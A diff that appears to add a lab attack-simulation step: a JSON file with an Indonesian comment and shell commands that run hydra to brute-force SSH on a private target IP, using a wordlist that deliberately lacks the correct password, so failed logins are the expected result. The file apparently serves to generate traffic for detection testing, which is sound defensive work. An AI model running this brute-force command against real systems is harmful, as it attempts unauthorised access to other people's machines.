@@ -1,0 +1,10 @@
+{
+  "comment": "Jalankan di ATTACKER. Brute force SSH ke IP privat target dengan daftar kata umum (tanpa password benar). Ganti TARGET_IP.",
+  "commands": [
+    "set -x",
+    "TARGET_IP=${TARGET_IP:?isi IP privat target}",
+    "USERNAME=${USERNAME:-testuser}",
+    "hydra -l $USERNAME -P /opt/attack/passwords.txt -t 4 -f ssh://${TARGET_IP} || true",
+    "echo sesi BRUTE FORCE selesai (kegagalan login adalah hasil yang diharapkan)"
+  ]
+}
